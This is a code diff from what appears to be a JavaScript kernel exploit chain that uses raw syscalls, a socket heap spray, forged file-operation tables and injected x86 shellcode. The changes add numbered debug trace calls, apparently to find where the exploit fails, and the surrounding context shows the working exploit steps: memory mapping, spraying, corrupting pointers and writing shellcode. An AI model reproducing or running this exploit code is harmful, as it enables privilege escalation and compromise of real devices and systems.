@@ -619,13 +619,16 @@ function run(){
                     RW.write32(A1,0); RW.write64(A1+8n,0); RW.write64(A1+0x10n,0); RW.write64(A1+0x18n,0);
                     RW.write64(A1+0x20n,MBUF); RW.write64(A1+0x28n,0);
                   };
+                  _hk("[10] sub0 setup");
                   zR(A1,0x60); sub0setup();
                   doSys(54,fd398,0xc0308203n,A1,0n,0n,pg398++);
                   plog("X1408S-CMD","sub0_validptr rv=0x"+RW.read64(SCR).toString(16));
+                  _hk("[11] mmap P=0x"+P.toString(16));
                   doSys6(477,P,0x100000n,7n,0x1012n,-1n,0n);
                   var maprv=RW.read64(SCR);
                   plog("X1408S-MAP","rv=0x"+maprv.toString(16));
-                  if(maprv!==P){ plog("X1408S-FAIL","map"); return; }
+                  _hk("[12] mmap rv=0x"+maprv.toString(16));
+                  if(maprv!==P){ plog("X1408S-FAIL","map"); _hk("[12x] mmap FAIL"); return; }
                   var PAY=0n;
                   try{
                     doSys6(477,0n,0x200000n,7n,0x1002n,-1n,0n);
@@ -639,12 +642,16 @@ function run(){
                     }
                   }catch(e){ PAY=0n; }
                   plog("X1408S-PAYMAP","pay=0x"+PAY.toString(16));
+                  _hk("[13] PAY=0x"+PAY.toString(16));
                   // safe fileops table at 0x7000: every slot returns 0 (NOOP_UC)
                   var SAFE_OPS=0x7000n;
+                  _hk("[14] SAFE_OPS setWindow base=0x1000");
                   RW.setWindow(SAFE_OPS); var soBase=Number(SAFE_OPS-RW.base);
+                  _hk("[15] SAFE_OPS writing soBase="+soBase+" rwBase=0x"+RW.base.toString(16));
                   for(var soOff=0; soOff<0x200; soOff+=0x30){
                     for(var so6=0;so6<6;so6++) RW.view.setBigUint64(soBase+soOff+so6*8, NOOP_UC, true);
                   }
+                  _hk("[16] SAFE_OPS done, sfk loop");
                   for(var sfk=2; sfk<=64; sfk++){
                     var sfa=BigInt(sfk)*0x4000n;
                     RW.setWindow(sfa); var sfO=Number(sfa-RW.base);
@@ -652,7 +659,9 @@ function run(){
                     RW.view.setUint32(sfO+0x24, 3, true);
                     RW.view.setUint32(sfO+0x28, 1, true);
                   }
+                  _hk("[17] sfk done, writing F");
                   for(var ff0=0;ff0<6;ff0++) RW.write64(F+BigInt(ff0*8), NOOP_UC);
+                  _hk("[18] F done, RBUF setup");
                   RW.setWindow(RBUF); var rbO=Number(RBUF-RW.base); for(var rb0=0; rb0<2040; rb0+=8) RW.view.setBigUint64(rbO+rb0,0n,true);
                   RW.write8(RBUF+1n,254); RW.write8(RBUF+3n,127);
                   RW.write32(OLEN,2040);
@@ -685,6 +694,7 @@ function run(){
                       if(sfd>=0n && sfd<0x1000n){ sprayFds.push(sfd); sprayCalls.push({num:105,args:[sfd,41n,51n,RBUF,2040n]}); }
                     }
                   }
+                  _hk("[19] spray done n="+sprayFds.length);
                   plog("X1408S-SPRAY","n="+sprayFds.length+" last=0x"+(sprayFds.length?sprayFds[sprayFds.length-1].toString(16):"0"));
                   var RLB=PAD+0xb80n;
                   RW.write64(RLB,192n); RW.write64(RLB+8n,192n);
@@ -708,6 +718,7 @@ function run(){
                   }
                   plog("X1408S-PERS","n="+pIdx.length+" first="+pFirst+" idx="+pIdx.join(","));
                   if(pIdx.length===0 || pIdx[pIdx.length-1]!==16){ plog("X1408S-ABORT","pers"); return; }
+                  _hk("[20] pers done, highMap start");
                   var highMap=[];
                   var highOk=true;
                   var hmSlots=[];
@@ -737,6 +748,7 @@ function run(){
                     }
                   }
                   plog("X1408S-HIMAP", highMap.join("|"));
+                  _hk("[21] highMap done ok="+highOk);
                   if(!highOk){ plog("X1408S-ABORT","himap"); return; }
 
                   var DA=PAD+0x900n;
@@ -764,7 +776,9 @@ function run(){
                     0x49,0xc7,0x43,0x20,0x37,0x13,0x00,0x00,
                     0x31,0xc0,
                     0xc3);
+                  _hk("[22] writing shellcode to SHELL_UC=0x"+SHELL_UC.toString(16));
                   RW.writeBytes(SHELL_UC, sh);
+                  _hk("[23] shell done, NOOP_UC + P/F writes");
                   RW.write8(NOOP_UC,0x31); RW.write8(NOOP_UC+1n,0xc0); RW.write8(NOOP_UC+2n,0xc3);
                   RW.write64(P+8n,F);
                   RW.write64(F+0x18n,SHELL_UC);
@@ -780,7 +794,7 @@ function run(){
                   doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
                   var rawConn=RW.read64(SCR);
                   plog("X1408S-LOGSOCK","fd=0x"+logFd.toString(16)+" rv=0x"+rawConn.toString(16));
-                  
+                  _hk("[24] logsock done, entering race setup");
 ;
                   RW.write64(P, P+0x800n);
                   RW.write64(P+0x20n, 0x1357246800000002n);
